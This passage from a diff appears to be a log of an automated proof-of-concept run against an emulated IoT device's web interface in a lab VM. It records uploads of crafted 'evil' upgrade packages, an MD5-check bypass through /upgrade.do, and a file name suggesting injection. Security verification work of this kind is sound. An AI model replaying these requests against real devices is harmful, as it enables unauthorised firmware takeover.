@@ -1,0 +1,59 @@
+started 3742607 hostfwd 127.0.0.1:43677 -> 10.0.2.15:80 2026-12-28T20:01:55.034241+00:00
+ready 21.01
+UpgradeFile.do?type=1 ===
+<<< HTTP 200  (0.06 s, 49 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+
+>>> multipart part name="upgardeFile" filename="evil_nomd5.upg" (16379 bytes of package data)
+=== STEP 4: POST /uploadUpgradeFile.do?type=1 ===
+<<< HTTP 200  (0.01 s, 49 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+
+>>> multipart part name="upgardeFile" filename="evil_md5.upg" (16440 bytes of package data)
+=== STEP 5: POST /uploadUpgradeFile.do?type=1 ===
+<<< HTTP 200  (0.01 s, 49 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upload_Success"}
+
+>>> multipart part name="upgardeFile" filename="evil_badmd5.upg" (16434 bytes of package data)
+=== STEP 6: POST /uploadUpgradeFile.do?type=1 ===
+<<< HTTP 200  (0.00 s, 99 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":0,"resultMessage":"MD5 checkout failure. There is a problem with the update file!!!"}
+
+=== STEP 7a: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_nomd5
+<<< HTTP 200  (0.02 s, 50 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+
+=== STEP 7b: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_md5
+<<< HTTP 200  (0.01 s, 50 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+
+=== STEP 7c: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/evil_badmd5
+<<< HTTP 200  (0.00 s, 50 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+
+=== STEP 7d: POST /upgrade.do ===
+>>> body: path=/usr/local/upgrades/bootpoc
+<<< HTTP 200  (0.01 s, 50 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"resultType":1,"resultMessage":"Upgrade_Success"}
+
+=== STEP 8: GET /getSystemInfo.do ===
+<<< HTTP 200  (0.01 s, 930 body bytes)
+<<< Content-Type: text/plain;charset=UTF-8
+<<< {"deviceName":"Unauthorized","deviceVersion":"1.1.1.1","deviceSerialnumber":"76b3c0fa-bbd0-3d4a-a9c7-d61d9c91181f","productName":"Unauthorized","liscenseStatus":0,"upgradeInfos":[{"name":"bootpoc","path":"/usr/local/upgrades/bootpoc","version":"7.7.7","lastModified":"2026-12-29 04:02:03","size":183,"md5":null},{"name":"pbi_pwned.txt;","path":"/usr/local/upgrades/pbi_pwned.txt;","version":"9.9.9","lastModified":"2026-12-29 04:02:17","size":16348,"md5":"69f50c739ff5fb4ea2eb22731e0822a7"},{"name":"evil_nomd5","path":"/usr/local/upgrades/evil_nomd5","version":"9.9.10","lastModified":"2026-12-29 04:02:17","size":16379,"md5":"eb0face8d116d96c08e732d4ea0eb74d"},{"name":"evil_md5","path":"/usr/local/upgrades/evil_md5","version":"9.9.11","lastModified":"2026-12-29 04:02:17","size":16440,"md5":"82e661ad44cb4998501c3000f25ab71e"}],"baseEmpowerInfo":null,"timeZoneID":"(GMT+8:00) Asia/Shanghai","systemTime":"2026/12/29 04:02:19"}
+
+### done 2026-12-29T04:02:21
+
+stopped 3742607 exit 0 2026-12-28T20:02:28.664987+00:00
+{"vm": "DIH-1000X__B04-17-6000V", "host_port": 43677, "accel": "kvm", "start": "2026-12-28T20:01:55.032859+00:00", "pocdir": "../poc/crafted", "pid": 3742607, "serial_ready": true, "elapsed_to_ready_s": 21.01, "poc_rc": 0, "exit_code": 0, "end": "2026-12-28T20:02:28.652370+00:00", "duration_s": 33.62, "evidence_marker": true, "poweroff_marker": true, "vm_left_behind": false}
+~/.conda/envs/iotverify/bin/python -I out/run_poc.py --pocdir ../poc/crafted   13.82s user 10.78s system 73% cpu 33.686 total
